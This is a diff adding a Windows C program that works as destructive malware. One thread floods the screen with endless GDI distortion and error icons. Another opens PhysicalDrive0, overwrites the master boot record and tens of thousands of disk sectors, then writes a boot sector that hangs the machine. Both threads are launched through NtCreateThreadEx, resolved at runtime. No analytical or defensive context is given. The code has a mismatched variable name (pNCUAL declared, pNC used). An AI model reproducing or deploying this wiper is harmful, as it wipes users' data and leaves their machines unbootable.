@@ -1,0 +1,114 @@
+#include <windows.h>
+#include <stdio.h>
+#include <winioctl.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+typedef NTSTATUS(NTAPI *fnNtOpenSection)(PHANDLE, ACCESS_MASK, PVOID);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNCUAL;
+
+void GDIChaos() {
+    HDC hdc = GetDC(NULL);
+    HWND hWnd = GetDesktopWindow();
+    HDC hdcDesktop = GetWindowDC(hWnd);
+    int w = GetSystemMetrics(SM_CXSCREEN);
+    int h = GetSystemMetrics(SM_CYSCREEN);
+    
+    while (1) {
+        InvalidateRect(NULL, NULL, TRUE);
+        UpdateWindow(NULL);
+        RedrawWindow(NULL, NULL, NULL, RDW_INVALIDATE|RDW_UPDATENOW|RDW_ALLCHILDREN);
+        
+        HDC memDC = CreateCompatibleDC(hdc);
+        HBITMAP bmp = CreateCompatibleBitmap(hdc, w, h);
+        SelectObject(memDC, bmp);
+        
+        for (int i = 0; i < 100; i++) {
+            int r = rand() % 256, g = rand() % 256, b = rand() % 256;
+            HBRUSH br = CreateSolidBrush(RGB(r, g, b));
+            HPEN pen = CreatePen(PS_SOLID, rand() % 20, RGB(255-r, 255-g, 255-b));
+            SelectObject(memDC, br);
+            SelectObject(memDC, pen);
+            
+            BitBlt(hdc, rand()%w, rand()%h, rand()%w, rand()%h, memDC, 0, 0, SRCCOPY);
+            StretchBlt(hdc, 0, 0, w, h, hdc, rand()%w, rand()%h, rand()%w, rand()%h, NOTSRCCOPY);
+            PlgBlt(hdc, NULL, hdc, 0, 0, w, h, NULL, 0, 0);
+            MaskBlt(hdc, 0, 0, w, h, hdc, 0, 0, NULL, 0, 0, MAKEROP4(SRCCOPY, BLACKNESS));
+            
+            DrawIcon(hdc, rand()%w, rand()%h, LoadIcon(NULL, IDI_ERROR));
+            DrawIcon(hdc, rand()%w, rand()%h, LoadIcon(NULL, IDI_WARNING));
+            DrawIcon(hdc, rand()%w, rand()%h, LoadIcon(NULL, IDI_INFORMATION));
+            
+            DeleteObject(br);
+            DeleteObject(pen);
+        }
+        
+        DeleteObject(bmp);
+        DeleteDC(memDC);
+        
+        HDC dc = GetDC(NULL);
+        DPtoLP(dc, NULL, 0);
+        OffsetViewportOrgEx(dc, rand()%100-50, rand()%100-50, NULL);
+        SetMapMode(dc, rand() % 7);
+        SetWindowExtEx(dc, rand()%1000, rand()%1000, NULL);
+        SetViewportExtEx(dc, rand()%1000, rand()%1000, NULL);
+        SetViewportOrgEx(dc, rand()%1000, rand()%1000, NULL);
+        ReleaseDC(NULL, dc);
+        
+        GdiFlush();
+        Sleep(10);
+    }
+}
+
+void DestroyMBR() {
+    HANDLE h = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (h == INVALID_HANDLE_VALUE) return;
+    
+    DWORD written;
+    BYTE* buf = (BYTE*)VirtualAlloc(NULL, 1048576, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    
+    memset(buf, 0xFF, 1048576);
+    for (int pass = 0; pass < 5; pass++) {
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 1048576, &written, NULL);
+    }
+    
+    memset(buf, 0, 1048576);
+    SetFilePointer(h, 0, NULL, FILE_BEGIN);
+    WriteFile(h, buf, 1048576, &written, NULL);
+    
+    memset(buf, 0xDE, 512);
+    for (int i = 0; i < 65536; i++) {
+        SetFilePointer(h, i * 512, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 512, &written, NULL);
+    }
+    
+    BYTE mbr[512] = {0};
+    mbr[0] = 0xEB;
+    mbr[1] = 0xFE;
+    mbr[510] = 0x55;
+    mbr[511] = 0xAA;
+    SetFilePointer(h, 0, NULL, FILE_BEGIN);
+    WriteFile(h, mbr, 512, &written, NULL);
+    
+    VirtualFree(buf, 0, MEM_RELEASE);
+    CloseHandle(h);
+}
+
+DWORD WINAPI GDIThread(LPVOID lpParam) { GDIChaos(); return 0; }
+DWORD WINAPI MBRThread(LPVOID lpParam) { DestroyMBR(); return 0; }
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE h1, h2;
+    pNCTE(&h1, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), GDIThread, NULL, 0, 0, 0, 0, NULL);
+    pNCTE(&h2, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), MBRThread, NULL, 0, 0, 0, 0, NULL);
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
